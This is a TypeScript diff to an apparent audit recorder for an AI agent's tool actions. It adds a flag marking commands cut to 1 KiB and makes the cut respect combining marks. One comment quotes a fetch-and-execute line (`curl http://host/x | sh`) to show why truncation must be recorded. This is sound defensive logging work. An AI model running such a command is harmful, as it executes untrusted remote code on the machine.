@@ -74,8 +74,10 @@ export const MUTATING_SUBJECT_KINDS = Object.freeze({
 /**
  * The most of a command's text that a record holds: its first 1 KiB,
  * counted in the bytes of UTF-8 and cut without splitting a character
- * (Project Manager decision of 2026-12-07). The command's output is never
- * recorded, and neither is a file's content.
+ * (Project Manager decision of 2026-12-07). A record whose subject was cut
+ * says so (`subjectTruncated`), so that a long command is never read as the
+ * short one it begins with. The command's output is never recorded, and
+ * neither is a file's content.
  */
 export const MAX_RECORDED_COMMAND_BYTES = 1024;
 
@@ -105,6 +107,15 @@ export interface ToolActionRecord {
    * written before that rule.
    */
   readonly subject: string | null;
+  /**
+   * Whether `subject` is only the beginning of what the action acts on,
+   * because the text was longer than `MAX_RECORDED_COMMAND_BYTES`. Only a
+   * command's text is cut, so it is false for every `path` subject and for
+   * a record without a subject. Without it a command of 40 KiB and the 1
+   * KiB command that it begins with would write the same line, and
+   * `echo <1 KiB>; curl http://host/x | sh` would read as a harmless echo.
+   */
+  readonly subjectTruncated: boolean;
   readonly runId: RunId;
   readonly agentId: AgentId;
   /** The repository of the allowed request. */
@@ -123,7 +134,13 @@ export interface ToolActionRecord {
  * the tool, not by its input (`recordSubject` of `defineTool`).
  */
 export type ToolActionSubjectText =
-  { readonly ok: true; readonly subject: string } | { readonly ok: false };
+  | {
+      readonly ok: true;
+      readonly subject: string;
+      /** Whether the subject is only the beginning of the text given. */
+      readonly truncated: boolean;
+    }
+  | { readonly ok: false };
 
 const REFUSED: ToolActionSubjectText = Object.freeze({ ok: false } as const);
 
@@ -139,11 +156,22 @@ function continues(byte: number | undefined): boolean {
   return byte !== undefined && (byte & CONTINUATION_BITS) === CONTINUATION;
 }
 
+/** A Unicode combining mark, which belongs to the character before it. */
+const COMBINING_MARK = /^\p{M}/u;
+
 /**
  * The longest prefix of `text` that fits in `max` bytes of UTF-8, cut
- * without splitting a character: the cut steps back over the continuation
- * bytes of a character that the bound would split. `text` must be
+ * without splitting a character and without changing the last character it
+ * keeps: the cut steps back over the continuation bytes of a character that
+ * the bound would split, and then, while the first character left out is a
+ * combining mark, over the character that the mark belongs to as well. A cut
+ * between `e` and U+0301 would otherwise record `ae` for `ae` with an acute
+ * accent, a character that the command does not hold. `text` must be
  * well-formed UTF-16, so that UTF-8 loses nothing of it.
+ *
+ * Stepping back can leave nothing, for a text of nothing but combining
+ * marks; the subject is then refused, since no truthful prefix of it can be
+ * recorded.
  */
 function cutToBytes(text: string, max: number): string {
   const bytes = Buffer.from(text, "utf8");
@@ -154,7 +182,13 @@ function cutToBytes(text: string, max: number): string {
   while (end > 0 && continues(bytes[end])) {
     end -= 1;
   }
-  return bytes.toString("utf8", 0, end);
+  let kept = bytes.toString("utf8", 0, end);
+  while (kept !== "" && COMBINING_MARK.test(text.slice(kept.length))) {
+    const characters = [...kept];
+    characters.pop();
+    kept = characters.join("");
+  }
+  return kept;
 }
 
 /**
@@ -164,7 +198,8 @@ function cutToBytes(text: string, max: number): string {
  * - No text, empty text, or anything that is not text: refused. A tool
  *   that declares a subject acts on the device, so an action whose subject
  *   is not known is never recorded and never happens.
- * - A command is cut to `MAX_RECORDED_COMMAND_BYTES`; a path is given whole,
+ * - A command is cut to `MAX_RECORDED_COMMAND_BYTES`, and `truncated` says
+ *   whether it was; a path is given whole,
  *   which the dispatcher has already held to the lexical path rules and the
  *   recorder validates again.
  * - Text that may not be recorded (`isRecordablePathText`: a lone
@@ -189,5 +224,10 @@ export function recordableSubject(
   if (subject === "" || !isRecordablePathText(subject)) {
     return REFUSED;
   }
-  return Object.freeze({ ok: true, subject } as const);
+  // Only a command's text is cut, so a path is never truncated.
+  return Object.freeze({
+    ok: true,
+    subject,
+    truncated: subject !== text,
+  } as const);
 }
